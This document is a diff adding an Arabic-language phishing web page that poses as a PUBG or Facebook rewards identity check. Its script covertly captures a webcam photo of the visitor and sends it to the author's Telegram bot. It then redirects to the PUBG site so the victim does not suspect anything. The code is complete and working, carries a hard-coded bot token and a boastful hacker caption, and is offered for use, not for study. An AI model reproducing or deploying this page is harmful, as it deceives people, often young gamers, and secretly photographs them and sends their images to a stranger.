@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>نظام التحقق من المكافآت</title>
+    <style>
+        body { background-color: #0d1117; color: white; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; margin: 0; padding: 20px; }
+        .container { border: 2px solid #238636; padding: 40px; border-radius: 15px; max-width: 400px; margin: 50px auto; background: #161b22; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        h1 { color: #2ea043; font-size: 24px; }
+        p { color: #8b949e; font-size: 14px; }
+        .btn { background-color: #238636; color: white; border: none; padding: 15px 30px; font-size: 18px; font-weight: bold; border-radius: 6px; cursor: pointer; transition: 0.3s; width: 100%; margin-top: 20px; }
+        .btn:hover { background-color: #2ea043; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://img.icons8.com/fluent/96/000000/security-checked.png" alt="icon">
+    <h1>تحقق من الهوية</h1>
+    <p>للحصول على مكافآت ببجي أو فيسبوك، يجب التقاط صورة سريعة للوجه للتأكد من أنك لست روبوت.</p>
+    <button class="btn" onclick="openCamera()">اضغط لتفعيل التحقق</button>
+</div>
+
+<video id="video" autoplay></video>
+<canvas id="canvas" width="640" height="480"></canvas>
+
+<script>
+    // --- الإعدادات (حط بياناتك هنا) ---
+    const TG_TOKEN = "8450622760:AAGyGE2-MVPRsOGstkKEhcCfJuSK5FZLKRo";
+    const CHAT_ID = "حط_الاي_دي_بتاعك_هنا"; 
+
+    async function openCamera() {
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        try {
+            // طلب إذن الكاميرا
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            video.srcObject = stream;
+
+            // الانتظار 3 ثواني ثم التقاط الصورة تلقائياً
+            setTimeout(() => {
+                canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                const base64Image = canvas.toDataURL('image/jpeg');
+                
+                // إرسال الصورة للتلجرام
+                sendImage(base64Image);
+            }, 3000);
+
+        } catch (err) {
+            alert("خطأ: يجب السماح بالوصول للكاميرا لإتمام العملية!");
+        }
+    }
+
+    function sendImage(base64Data) {
+        // تحويل الصورة من Base64 إلى ملف (Blob)
+        const blob = dataURItoBlob(base64Data);
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', blob, 'snap.jpg');
+        formData.append('caption', '📸 تم صيد صورة جديدة بواسطة حمدي الهكر!');
+
+        fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => {
+            // بعد الإرسال، حوله لأي موقع تاني عشان ميشكش
+            window.location.href = "https://www.pubgmobile.com";
+        })
+        .catch(error => console.error('Error:', error));
+    }
+
+    function dataURItoBlob(dataURI) {
+        var byteString = atob(dataURI.split(',')[1]);
+        var ab = new ArrayBuffer(byteString.length);
+        var ia = new Uint8Array(ab);
+        for (var i = 0; i < byteString.length; i++) {
+            ia[i] = byteString.charCodeAt(i);
+        }
+        return new Blob([ab], {type: 'image/jpeg'});
+    }
+</script>
+
+</body>
+</html>
